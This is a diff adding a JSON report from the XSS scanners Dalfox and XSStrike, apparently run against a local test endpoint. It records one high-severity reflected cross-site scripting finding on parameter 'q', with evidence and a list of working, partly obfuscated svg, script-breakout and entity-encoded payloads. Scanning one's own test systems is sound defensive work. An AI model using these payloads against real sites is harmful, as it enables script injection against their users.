@@ -1,0 +1,29 @@
+[
+  {
+    "injection_point": "http://localhost:8888/xss/reflect?q=",
+    "base_url": "http://localhost:8888/xss/reflect",
+    "path": "/xss/reflect",
+    "parameter": "q",
+    "best_payload": "'><sVg/onload=alert(1) class=dalfox>",
+    "severity": "High",
+    "type": "V",
+    "confidence": 0,
+    "source": "Dalfox",
+    "evidence": "1 line:  >搜索结果：test'><sVg/onload=alert(1) class=dalfox></h2><form method='GET' ",
+    "cwe": "CWE-79",
+    "method": "GET",
+    "total_payloads": 12,
+    "sources": [
+      "XSStrike",
+      "Dalfox"
+    ],
+    "score": 190,
+    "all_payloads": [
+      "'><sVg/onload=alert(1) class=dalfox>",
+      "\"><svg/class=\"dalfox\"onLoad=alert(1)>",
+      "</ScriPt><sCripT class=dalfox>alert(1)</sCriPt>",
+      "'><sVg/onload=alert(1) class=dalfox>",
+      "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f"
+    ]
+  }
+]
